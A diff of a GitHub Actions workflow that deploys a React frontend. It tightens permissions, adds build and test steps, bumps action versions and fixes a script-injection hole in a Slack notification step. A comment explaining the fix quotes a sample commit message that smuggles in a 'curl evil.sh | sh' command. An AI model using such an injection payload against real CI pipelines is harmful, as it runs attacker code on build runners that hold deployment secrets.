@@ -8,8 +8,14 @@ on:
     paths:
       - frontend/react/**
 
+# Least privilege: read-only by default; the deploy job widens it below.
+permissions:
+  contents: read
+
 jobs:
   deploy:
+    permissions:
+      contents: write   # the job commits and pushes the Dockerrun.aws.json tag bump
     if: false
     runs-on: ubuntu-latest
     defaults:
@@ -17,12 +23,29 @@ jobs:
         working-directory: ./frontend/react
 
     steps:
-      - uses: actions/checkout@v3
+      - uses: actions/checkout@v4
+      - uses: actions/setup-node@v4
+        with:
+          node-version-file: frontend/react/.nvmrc
+          cache: npm
+          cache-dependency-path: frontend/react/package-lock.json
+      - name: Build and test before shipping
+        run: |
+          npm ci
+          npm run build
+          npm run test:run
       - name: Slack commit message and sha
-        run: >
-          curl -X POST -H 'Content-type: application/json'
-          --data '{"text":":github: ${{ github.server_url }}/${{ github.repository }}/commit/${{ github.sha }} - ${{ github.event.head_commit.message }}"}' 
-          ${{ secrets.SLACK_WEBHOOK_URL }}
+        # The commit message is untrusted input: whoever pushes chooses it. Interpolating
+        # ${{ }} straight into run: pastes it into the script BEFORE bash parses it, so a
+        # message like  x"}' ; curl evil.sh | sh ; echo '  would run. Via env: bash only
+        # ever sees a variable, and jq builds the JSON so quotes and newlines are escaped.
+        env:
+          COMMIT_MESSAGE: ${{ github.event.head_commit.message }}
+          COMMIT_URL: ${{ github.server_url }}/${{ github.repository }}/commit/${{ github.sha }}
+          SLACK_WEBHOOK_URL: ${{ secrets.SLACK_WEBHOOK_URL }}
+        run: |
+          jq -n --arg text ":github: $COMMIT_URL - $COMMIT_MESSAGE" '{text: $text}' |
+            curl -sS -X POST -H 'Content-type: application/json' --data @- "$SLACK_WEBHOOK_URL"
       - name: Send Slack Message
         run: >
           curl -X POST -H 'Content-type: application/json'
@@ -32,7 +55,7 @@ jobs:
         id: build-number
         run: echo "BUILD_NUMBER=$(date '+%d.%m.%Y.%H.%M.%S')" >> $GITHUB_OUTPUT
       - name: Login to Docker Hub
-        uses: docker/login-action@v2
+        uses: docker/login-action@v3
         with:
           username: ${{ secrets.DOCKERHUB_USERNAME }}
           password: ${{ secrets.DOCKERHUB_ACCESS_TOKEN }}
@@ -43,7 +66,8 @@ jobs:
           REPO=amigoscode-react \
           TAG=${{ steps.build-number.outputs.BUILD_NUMBER }} \
           ../../.ci/build-publish.sh . \
-            --build-arg api_base_url=http://amigoscodeapi-env.eba-ymxutmev.eu-west-1.elasticbeanstalk.com:8080
+            --build-arg api_base_url=http://amigoscodeapi-env.eba-ymxutmev.eu-west-1.elasticbeanstalk.com:8080 \
+            --build-arg notification_api_base_url=http://amigoscodeapi-env.eba-ymxutmev.eu-west-1.elasticbeanstalk.com:8081
       - name: Send Slack Message
         run: >
           curl -X POST -H 'Content-type: application/json' 
